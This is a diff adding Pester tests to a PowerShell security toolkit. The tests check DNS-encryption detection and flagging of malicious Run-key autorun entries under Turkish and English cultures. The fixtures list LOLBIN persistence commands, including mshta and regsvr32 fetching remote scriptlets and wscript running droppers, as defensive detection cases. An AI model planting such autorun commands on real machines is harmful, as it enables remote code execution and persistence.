@@ -395,4 +395,118 @@ Describe "Turkish culture (tr-TR) case-insensitive matching" {
             Should -Invoke Remove-MpPreference -Times 0 -Exactly -ParameterFilter { $ExclusionPath -contains 'D:\Games' }
         }
     }
+
+    Describe "Test-KaanHealthCheck encrypted DNS detection" -ForEach @(
+        @{ Culture = 'tr-TR' },
+        @{ Culture = 'en-US' }
+    ) {
+        BeforeAll {
+            . (Join-Path $script:repoRoot "functions\public\Test-KaanHealthCheck.ps1")
+        }
+
+        BeforeEach {
+            $script:savedTestCulture = [System.Threading.Thread]::CurrentThread.CurrentCulture
+            [System.Threading.Thread]::CurrentThread.CurrentCulture = [System.Globalization.CultureInfo]::GetCultureInfo($Culture)
+        }
+
+        AfterEach {
+            [System.Threading.Thread]::CurrentThread.CurrentCulture = $script:savedTestCulture
+        }
+
+        It "correctly identifies '<Protocol>' as encrypted under <Culture>" -TestCases @(
+            @{ Protocol = 'quic' },
+            @{ Protocol = 'QUIC' },
+            @{ Protocol = 'Quic' },
+            @{ Protocol = 'doh' },
+            @{ Protocol = 'DOH' },
+            @{ Protocol = 'DoH' },
+            @{ Protocol = 'dot' },
+            @{ Protocol = 'DOT' },
+            @{ Protocol = 'doq' },
+            @{ Protocol = 'DOQ' },
+            @{ Protocol = 'https' },
+            @{ Protocol = 'HTTPS' },
+            @{ Protocol = 'tls' },
+            @{ Protocol = 'TLS' }
+        ) {
+            Mock Invoke-RestMethod { [pscustomobject]@{ protocol = $Protocol } }
+
+            $health = Test-KaanHealthCheck
+            $dns = $health.Results | Where-Object { $_.Name -eq 'DNS sifreleme canli dogrulama' }
+
+            $dns.Status | Should -Be 'PASS'
+            $dns.Summary | Should -BeLike "DNS trafigi sifreli: $Protocol"
+        }
+
+        It "flags unencrypted protocol '<Protocol>' as FAIL under <Culture>" -TestCases @(
+            @{ Protocol = 'udp' },
+            @{ Protocol = 'plain' },
+            @{ Protocol = 'tcp' }
+        ) {
+            Mock Invoke-RestMethod { [pscustomobject]@{ protocol = $Protocol } }
+
+            $health = Test-KaanHealthCheck
+            $dns = $health.Results | Where-Object { $_.Name -eq 'DNS sifreleme canli dogrulama' }
+
+            $dns.Status | Should -Be 'FAIL'
+            $dns.Summary | Should -BeLike 'DNS duz metin (UDP/53) gidiyor*'
+        }
+    }
+
+    Describe "Invoke-KaanStealerHunter LOLBIN persistence" -ForEach @(
+        @{ Culture = 'tr-TR' },
+        @{ Culture = 'en-US' }
+    ) {
+        BeforeAll {
+            . (Join-Path $script:repoRoot "functions\public\Invoke-KaanStealerHunter.ps1")
+            . (Join-Path $script:repoRoot "functions\private\Get-KaanCanaryDecoyPlan.ps1")
+            . (Join-Path $script:repoRoot "functions\private\ConvertTo-KaanRoundtripUtcText.ps1")
+        }
+
+        BeforeEach {
+            $script:savedTestCulture = [System.Threading.Thread]::CurrentThread.CurrentCulture
+            [System.Threading.Thread]::CurrentThread.CurrentCulture = [System.Globalization.CultureInfo]::GetCultureInfo($Culture)
+            $script:runValue = ''
+            Mock Get-CimInstance { @() } -ParameterFilter { $ClassName -eq 'Win32_Process' }
+            Mock Test-Path { $LiteralPath -eq 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' }
+            Mock Get-ItemProperty { [pscustomobject]@{ Malicious = $script:runValue } }
+        }
+
+        AfterEach {
+            [System.Threading.Thread]::CurrentThread.CurrentCulture = $script:savedTestCulture
+        }
+
+        It "flags LOLBIN autorun entry '<Command>' as suspicious persistence under <Culture>" -TestCases @(
+            @{ Command = 'C:\WINDOWS\SYSTEM32\WSCRIPT.EXE //B C:\USERS\PUBLIC\DROPPER.VBS' },
+            @{ Command = 'C:\Windows\System32\wscript.exe //b C:\Users\Public\dropper.vbs' },
+            @{ Command = 'C:\WINDOWS\SYSTEM32\CSCRIPT.EXE C:\USERS\PUBLIC\SCRIPT.JS' },
+            @{ Command = 'C:\Windows\System32\cscript.exe C:\Users\Public\script.js' },
+            @{ Command = 'C:\WINDOWS\SYSTEM32\MSHTA.EXE http://example.com/a.hta C:\USERS\PUBLIC\a' },
+            @{ Command = 'C:\WINDOWS\SYSTEM32\RUNDLL32.EXE C:\USERS\PUBLIC\PAYLOAD.DLL,Entry' },
+            @{ Command = 'C:\WINDOWS\SYSTEM32\REGSVR32.EXE /s /u /i:http://example.com/a C:\USERS\PUBLIC\scrobj.dll' },
+            @{ Command = 'wscript.exe C:\Users\test\AppData\Local\Temp\dropper.vbs' },
+            @{ Command = 'WSCRIPT.EXE C:\USERS\TEST\APPDATA\LOCAL\TEMP\DROPPER.VBS' },
+            @{ Command = 'cscript.exe C:\ProgramData\evil.js' },
+            @{ Command = 'CSCRIPT.EXE C:\PROGRAMDATA\EVIL.JS' }
+        ) {
+            $script:runValue = $Command
+            $findings = @(Invoke-KaanStealerHunter | Where-Object Category -eq 'Zararli Baslangic Kaliciligi')
+
+            $findings.Count | Should -Be 1
+            $findings[0].Target | Should -Be 'Malicious'
+            $findings[0].Path | Should -Be $Command
+            $findings[0].Severity | Should -Be 'Yuksek'
+        }
+
+        It "does not flag benign autorun '<Command>' under <Culture>" -TestCases @(
+            @{ Command = 'notepad.exe C:\Users\Public\readme.txt' },
+            @{ Command = 'calc.exe' },
+            @{ Command = 'C:\Program Files\App\app.exe' }
+        ) {
+            $script:runValue = $Command
+            $findings = @(Invoke-KaanStealerHunter | Where-Object Category -eq 'Zararli Baslangic Kaliciligi')
+
+            $findings.Count | Should -Be 0
+        }
+    }
 }
